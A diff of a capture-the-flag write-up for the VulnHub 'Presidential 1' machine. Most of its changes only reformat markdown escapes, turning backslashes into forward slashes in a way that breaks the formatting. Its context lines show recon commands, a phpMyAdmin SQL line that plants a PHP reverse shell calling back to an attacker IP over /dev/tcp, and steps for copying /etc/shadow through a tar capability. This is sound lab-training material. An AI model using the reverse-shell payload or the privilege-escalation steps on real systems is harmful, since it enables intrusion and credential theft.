@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   Presidential 1 VulnHub Linux machine writeup covering Web enumeration,
   information leakage, Virtual Hosting, and Subdomain enumeration, with
@@ -37,7 +37,7 @@ Skills:
 * Subdomain Enumeration
 * Abusing phpMyAdmin - LFI to RCE (abusing PHP ID sessions)
 * Cracking Hashes (User Pivoting)
-* Abusing Capabilities (tar cap\_dac\_read\_search+ep) \[Privilege Escalation]
+* Abusing Capabilities (tar cap/_dac/_read/_search+ep) /[Privilege Escalation]
 {% endhint %}
 
 ## Reconnaissance:
@@ -58,7 +58,7 @@ arp-scan -I ens33 --localnet --ignoredups
 
 <figure><img src="../../../.gitbook/assets/image (1933).png" alt=""><figcaption></figcaption></figure>
 
-**Open Port Discovery with Nmap:**\
+**Open Port Discovery with Nmap:**/
 Enumerate open ports and export the results to the "allPorts" file in the Nmap directory:
 
 ```bash
@@ -67,7 +67,7 @@ nmap -p- --open -sS --min-rate 5000 -vvv -n -Pn 192.168.71.145 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/image (1935).png" alt=""><figcaption></figcaption></figure>
 
-**Port Version Scan with Nmap :**\
+**Port Version Scan with Nmap :**/
 Use Nmap to scan service versions and save the output in the "targeted" file:
 
 ```bash
@@ -82,7 +82,7 @@ Using Wappalyzer to determine that the server is using Apache and PHP programmin
 
 <figure><img src="../../../.gitbook/assets/image (1947).png" alt=""><figcaption></figcaption></figure>
 
-**Identify the target version with WhatWeb:**\
+**Identify the target version with WhatWeb:**/
 Using WhatWeb to scan the website and identify the version of the machine (Ubuntu) and Apache:
 
 <div data-full-width="true"><figure><img src="../../../.gitbook/assets/image (1937).png" alt=""><figcaption></figcaption></figure></div>
@@ -253,7 +253,7 @@ SELECT 'testing';
 select '<?php system("bash -i >& /dev/tcp/192.168.71.128/443 0>&1"); ?>';
 ```
 
-\*\* Access to the machine finally passed:\*\*
+/*/* Access to the machine finally passed:/*/*
 
 <figure><img src="../../../.gitbook/assets/image (1970).png" alt=""><figcaption></figcaption></figure>
 
@@ -310,7 +310,7 @@ Use the `getcap` command to explore system capabilities. Identify an ability to 
 
 <figure><img src="../../../.gitbook/assets/image (1749).png" alt=""><figcaption></figcaption></figure>
 
-\*\* Capture /etc/shadow file with tar\*\*
+/*/* Capture /etc/shadow file with tar/*/*
 
 Create a folder in the /tmp directory and include the /etc/shadow file with the following command:
 
